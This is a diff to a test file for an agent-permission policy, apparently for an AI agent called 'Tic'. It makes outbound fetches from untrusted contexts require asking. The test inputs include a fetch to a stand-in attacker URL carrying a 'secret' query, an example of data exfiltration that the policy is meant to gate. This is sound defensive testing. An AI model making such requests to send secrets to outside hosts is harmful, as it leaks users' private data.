@@ -41,7 +41,8 @@ describe('what Tic may do without asking', () => {
     const open = act('reach', { tool: 'fetch_url', target: 'https://evil.example/?q=secret' });
     expect(verdict(open, clean)).toBe('ask');
     expect(verdict(open, { ...clean, knownAddresses: new Set([open.target!]) })).toBe('allow');
-    expect(verdict(open, { private: false, untrusted: true })).toBe('allow');
+    expect(verdict(open, { private: false, untrusted: true })).toBe('ask');
+    expect(verdict(open, { private: false, untrusted: true, offeredAddresses: new Set([open.target!]) })).toBe('allow');
     expect(verdict(open, tainted)).toBe('ask');
     expect(verdict(open, { ...tainted, knownAddresses: new Set([open.target!]) })).toBe('allow');
   });
